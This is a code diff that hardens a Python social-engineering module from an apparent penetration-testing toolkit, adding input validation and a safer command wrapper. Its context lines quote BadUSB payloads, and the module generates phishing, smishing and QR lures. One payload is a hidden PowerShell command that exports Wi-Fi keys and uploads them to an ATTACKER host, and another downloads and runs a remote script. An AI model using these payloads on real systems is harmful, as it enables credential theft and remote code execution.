@@ -6,6 +6,7 @@
 """
 
 import subprocess
+from modules import safe_exec
 import os
 import threading
 import tempfile
@@ -141,7 +142,8 @@ class SocialEngineeringModule:
             template = "invoice"
 
         t = templates[template]
-        ref = hashlib.md5(target_email.encode()).hexdigest()[:8].upper()
+        # usedforsecurity=False: short reference id for the simulation, not security
+        ref = hashlib.md5(target_email.encode(), usedforsecurity=False).hexdigest()[:8].upper()
 
         body = t["body"].format(
             name=target_name,
@@ -283,6 +285,7 @@ server.serve_forever()
     # ─────────────────────────────────────────────────────────────
     def vishing_script(self, target, scenario):
         """Generate a vishing (voice phishing) call script."""
+        target = safe_exec.validate_arg(target, field="target")
         scenarios = {
             "IT_helpdesk": {
                 "title": "IT Helpdesk Password Reset",
@@ -390,6 +393,7 @@ server.serve_forever()
     # ─────────────────────────────────────────────────────────────
     def smishing_create(self, target, message_type="delivery"):
         """Generate SMS phishing messages."""
+        target = safe_exec.validate_arg(target, field="target")
         message_types = {
             "delivery": [
                 "{target}: Your package is ready for pickup. Confirm delivery address: {url}",
@@ -709,8 +713,7 @@ server.serve_forever()
                     "DELAY 500\n"
                     "REM Execute payload\n"
                     "STRING echo 'BadUSB test - unauthorized access demonstrated'\n"
-                    "ENTER\n"
-                ),
+                    "ENTER\n"),
                 "platform": "universal",
             },
             "wifi_creds_exfil": {
@@ -722,8 +725,7 @@ server.serve_forever()
                     "CTRL SHIFT t\n"
                     "DELAY 500\n"
                     "STRING powershell -w hidden -c \"$p=netsh wlan export profile key=plain|% Select-String keyMaterial; $c=New-Object Net.WebClient; $c.UploadString('http://ATTACKER/exfil',$p)\"\n"
-                    "ENTER\n"
-                ),
+                    "ENTER\n"),
                 "platform": "windows",
             },
             "lock_workstation": {
@@ -741,8 +743,7 @@ server.serve_forever()
                     "CTRL SHIFT t\n"
                     "DELAY 500\n"
                     "STRING powershell -nop -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER/payload.ps1')\"\n"
-                    "ENTER\n"
-                ),
+                    "ENTER\n"),
                 "platform": "windows",
             },
         }
@@ -779,6 +780,7 @@ server.serve_forever()
     # ─────────────────────────────────────────────────────────────
     def qrcode_phishing(self, url):
         """Generate a malicious QR code for phishing (uses qrcode library if available)."""
+        url = safe_exec.validate_arg(url, field="url")
         self.log(f"Generating QR code for phishing URL: {url}", "warning")
 
         output_dir = os.path.join(tempfile.gettempdir(), "qr_phishing")
@@ -817,6 +819,7 @@ server.serve_forever()
 
     def _generate_qr_svg(self, url):
         """Minimal QR-like SVG placeholder (real implementation should use qrcode lib)."""
+        url = safe_exec.validate_arg(url, field="url")
         return f"""<?xml version="1.0" encoding="UTF-8"?>
 <svg xmlns="http://www.w3.org/2000/svg" width="300" height="300" viewBox="0 0 300 300">
   <rect width="300" height="300" fill="white"/>
@@ -968,6 +971,7 @@ server.serve_forever()
     # ─────────────────────────────────────────────────────────────
     def impersonation_test(self, target, method="badge"):
         """Test impersonation scenarios against a target."""
+        target = safe_exec.validate_arg(target, field="target")
         methods = {
             "badge": {
                 "title": "Badge / ID Impersonation",
@@ -1165,9 +1169,7 @@ server.serve_forever()
     def run_command(self, cmd, timeout=30):
         """Execute a shell command and return stdout."""
         try:
-            result = subprocess.run(
-                cmd, shell=True, capture_output=True, text=True, timeout=timeout
-            )
+            result = safe_exec.completed_pipe(cmd, timeout=timeout)
             return result.stdout
         except Exception:
             return None
